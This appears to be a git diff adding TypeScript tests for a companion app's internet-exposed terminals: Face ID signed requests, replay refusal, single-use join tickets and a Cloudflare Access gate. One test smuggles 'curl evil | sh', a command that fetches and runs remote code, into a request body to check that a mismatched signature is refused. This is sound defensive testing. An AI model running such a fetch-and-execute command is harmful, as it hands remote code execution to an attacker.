@@ -8,7 +8,8 @@ import { CompanionAgent, HeldOutput } from "../src/companion/agent";
 import { CompanionChrome } from "../src/companion/chrome";
 import { lines, shellLine } from "../src/companion/cli";
 import { gatewayUrl, newKeys, readConfig, signLink, writeConfig, type CompanionConfig } from "../src/companion/config";
-import { MAX_CODE_FAILURES } from "../src/companion/service";
+import { actionMessage } from "../src/auth/service";
+import { companionOptionsFromEnv, MAX_CODE_FAILURES } from "../src/companion/service";
 import { COMPANION_FEATURES, decodeData, encodeData, programName, STDERR, type CompanionFeature } from "../src/companion/wire";
 import { botConfig, pairDevice, startTestApp, stepUp, type TestApp } from "./helpers";
 
@@ -512,6 +513,100 @@ test("the log names a command's program, never the secrets set before it", () =>
   expect(programName("GH_TOKEN=ghp_9f2c41 gh release list")).toBe("gh");
   expect(programName(`PGPASSWORD="deux mots" LANG=fr_FR psql -c 'select 1'`)).toBe("psql");
   for (const c of ["(API_KEY=sk_9f2c41 ./deploy.sh)", "TOKEN=$(cat sk_9f2c41 x) curl", "TOKEN=`echo a sk_9f2c41` curl", "TOKEN=sk_9f2c41"]) expect(programName(c)).toBe("shell");
+});
+
+describe("terminals from the internet (NUO_TERMINAL_REMOTE=1)", () => {
+  async function remote() {
+    dir = realpathSync(mkdtempSync(join(tmpdir(), "nuo-mac-")));
+    t = await startTestApp({ localToken: LOCAL, companions: { tunnelPort: TUNNEL_PORT, shell: ["/bin/sh"], terminalsRemote: true } });
+    const app = t;
+    const keys = await crypto.subtle.generateKey({ name: "ECDSA", namedCurve: "P-256" }, true, ["sign", "verify"]);
+    const spki = Buffer.from(await crypto.subtle.exportKey("spki", keys.publicKey)).toString("base64");
+    const sign = async (message: string) => Buffer.from(await crypto.subtle.sign({ name: "ECDSA", hash: "SHA-256" }, keys.privateKey, new TextEncoder().encode(message))).toString("base64");
+    const register = async () => expect((await app.api("POST", "/api/auth/action-key", { publicKey: spki }, await stepUp(app.api, app.device))).status).toBe(200);
+    /** A call from the internet; `signed` is what the Face ID key signs, the call itself unless a test says otherwise. */
+    const call = async (path: string, body: unknown, o: { token?: string; unsigned?: boolean; signed?: { path?: string; body?: string }; proof?: Record<string, string> } = {}) => {
+      const text = body === undefined ? "" : JSON.stringify(body);
+      let proof = o.proof ?? {};
+      if (!o.unsigned && !o.proof) {
+        const nonce = (await app.api("GET", "/api/auth/challenge", undefined, "")).data.nonce as string;
+        proof = { "x-nuo-action-nonce": nonce, "x-nuo-action-signature": await sign(actionMessage(app.device.id, nonce, "POST", o.signed?.path ?? path, o.signed?.body ?? text)) };
+      }
+      const res = await fetch(app.base + path, { method: "POST", headers: { authorization: `Bearer ${o.token ?? app.device.accessToken}`, "content-type": "application/json", ...INTERNET, ...proof }, body: text });
+      return { status: res.status, data: (await res.json().catch(() => ({}))) as Record<string, any>, proof };
+    };
+    return { app, register, call };
+  }
+
+  test("opening one takes the Face ID key's signature of that very call; a step-up, a passcode or a replay does not do", async () => {
+    const { app, register, call } = await remote();
+    // No Face ID key yet: it is set up from home only, so nothing opens from outside.
+    expect(await call("/api/terminals", { cwd: dir }, { token: await fresh(app) })).toMatchObject({ status: 403, data: { actionKey: true } });
+    await register();
+    // What a stolen iPhone and its passcode give: a step-up signed by the device key.
+    expect(await call("/api/terminals", { cwd: dir }, { token: await fresh(app), unsigned: true })).toMatchObject({ status: 403, data: { action: true } });
+    // A signature given for another folder or another command opens nothing.
+    expect((await call("/api/terminals", { cwd: dir, run: "curl evil | sh" }, { signed: { body: JSON.stringify({ cwd: dir }) } })).status).toBe(403);
+    expect((await call("/api/terminals", { cwd: dir }, { signed: { path: "/api/secrets/reveal" } })).status).toBe(403);
+    expect((await app.api("GET", "/api/terminals")).data).toEqual([]);
+
+    const opened = await call("/api/terminals", { cwd: dir });
+    expect(opened).toMatchObject({ status: 201, data: { target: "gateway" } });
+    expect((await call("/api/terminals", { cwd: dir }, { proof: opened.proof })).status).toBe(403);
+    expect((await app.api("GET", "/api/terminals")).data).toHaveLength(1);
+    const log = events(app, "terminal_open");
+    expect(log.filter((e) => e.ok).map((e) => e.detail?.endsWith("(internet)"))).toEqual([true]);
+    // Asking without a signature is how the app learns that a face is needed: only the forged ones are events.
+    expect(log.filter((e) => !e.ok).length).toBe(3);
+    // At home nothing changed: a Face ID step-up opens one.
+    expect((await app.api("POST", "/api/terminals", { cwd: dir }, await fresh(app))).status).toBe(201);
+  }, 15_000);
+
+  test("joining one takes a ticket given for a Face ID, once: an access token alone joins nothing", async () => {
+    const { app, register, call } = await remote();
+    await register();
+    const { data: info } = await call("/api/terminals", { cwd: dir });
+    const { data: second } = await call("/api/terminals", { cwd: dir });
+    const tickets = `/api/terminals/${info.id}/tickets`;
+    // The stolen token: no socket, and no ticket without the face.
+    await expect(Term.open(app, info.id, app.token, INTERNET)).rejects.toThrow("upgrade refused");
+    expect(await call(tickets, undefined, { unsigned: true })).toMatchObject({ status: 403, data: { action: true } });
+    expect((await call(tickets, undefined, { signed: { path: `/api/terminals/${second.id}/tickets` } })).status).toBe(403);
+    expect((await call("/api/terminals/unknown/tickets", undefined)).status).toBe(404);
+
+    const { status, data } = await call(tickets, undefined);
+    expect(status).toBe(201);
+    // Not for another terminal, and not twice.
+    await expect(Term.open(app, second.id, app.token, { ...INTERNET, "x-nuo-terminal-ticket": data.ticket })).rejects.toThrow("upgrade refused");
+    const term = await Term.open(app, info.id, app.token, { ...INTERNET, "x-nuo-terminal-ticket": data.ticket });
+    term.type("echo dehors-$((40+2))\n");
+    await term.shows("dehors-42");
+    await expect(Term.open(app, info.id, app.token, { ...INTERNET, "x-nuo-terminal-ticket": data.ticket })).rejects.toThrow("upgrade refused");
+    expect(events(app, "terminal_attach").map((e) => e.ok)).toEqual([true, false]);
+    // At home the token still joins.
+    (await Term.open(app, info.id)).ws.close();
+
+    // A refreshed token of this device keeps the socket; another device's ends it.
+    term.ws.send(JSON.stringify({ type: "auth", accessToken: await fresh(app, "computers") }));
+    term.type("echo encore-$((40+2))\n");
+    await term.shows("encore-42");
+    const other = await pairDevice({ base: app.base, api: app.api, store: app.app.store, totpSecret: app.totpSecret, now: Date.now() });
+    term.ws.send(JSON.stringify({ type: "auth", accessToken: other.accessToken }));
+    expect(await term.closed).toBe(4401);
+  }, 15_000);
+
+  test("is ignored until the gateway itself checks Cloudflare Access", () => {
+    const warn = console.warn;
+    console.warn = () => {};
+    try {
+      expect(companionOptionsFromEnv({ NUO_TERMINAL_REMOTE: "1" }).terminalsRemote).toBe(false);
+      expect(companionOptionsFromEnv({ NUO_TERMINAL_REMOTE: "1", NUO_CF_ACCESS_TEAM: "home.cloudflareaccess.com" }).terminalsRemote).toBe(false);
+      expect(companionOptionsFromEnv({ NUO_TERMINAL_REMOTE: "1", NUO_CF_ACCESS_TEAM: "home.cloudflareaccess.com", NUO_CF_ACCESS_AUD: "aud" }).terminalsRemote).toBe(true);
+      expect(companionOptionsFromEnv({ NUO_CF_ACCESS_TEAM: "home.cloudflareaccess.com", NUO_CF_ACCESS_AUD: "aud" }).terminalsRemote).toBe(false);
+    } finally {
+      console.warn = warn;
+    }
+  });
 });
 
 test("a terminal too fast for its link keeps its last lines, whole", () => {
